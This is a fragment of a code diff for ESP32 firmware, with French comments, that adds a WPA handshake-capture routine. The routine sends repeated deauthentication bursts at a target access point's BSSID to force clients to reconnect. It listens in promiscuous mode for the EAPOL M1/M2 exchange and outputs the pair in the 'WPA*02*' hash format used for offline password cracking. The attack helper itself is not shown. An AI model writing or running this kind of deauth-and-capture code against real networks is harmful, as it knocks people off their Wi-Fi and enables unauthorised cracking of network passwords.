+             (unsigned)bssid[4], (unsigned)bssid[5], ssid, (unsigned)channel,
+             (unsigned)timeout_s);
+
+    const int64_t end = esp_timer_get_time() + (int64_t)timeout_s * 1000000;
+    int64_t last_burst = 0;
+    uint16_t seq = 0;
+
+    while (!radio_should_stop() && !s_hs.found && esp_timer_get_time() < end) {
+        // Une fois un M1 vu, plus de rafale : un nouveau deauth ferait repartir le client de
+        // zéro au lieu de laisser arriver son M2.
+        const int64_t now = esp_timer_get_time();
+        if (!m1_seen() &&
+            (last_burst == 0 || (now - last_burst) >= (int64_t)HANDSHAKE_REBURST_MS * 1000)) {
+            deauth_burst(bssid, &seq);
+            last_burst = esp_timer_get_time();
+        }
+        vTaskDelay(pdMS_TO_TICKS(HANDSHAKE_POLL_MS));
+        radio_wdt_reset();
+    }
+
+cleanup:
+    // Fermer la fenêtre d'écoute AVANT de relire l'état : plus aucun callback ne peut l'écrire.
+    s_listen = false;
+    if (promisc) {
+        esp_wifi_set_promiscuous(false);
+        esp_wifi_set_promiscuous_rx_cb(NULL);
+    }
+    radio_restore(orig_mac, mac_set);
+
+    if (s_hs.found) {
+        format_handshake(out, ssid);
+        ESP_LOGW(TAG, "handshake : paire M1+M2 de « %s » (WPA*02*, %u o EAPOL)", ssid,
+                 (unsigned)s_hs.eapol_len);
+        return ESP_OK;
+    }
+    if (err != ESP_OK) {
+        return err;
+    }
+    ESP_LOGW(TAG, "handshake : aucune paire M1+M2 pour « %s » en %u s", ssid, (unsigned)timeout_s);
+    return ESP_ERR_NOT_FOUND;
 }
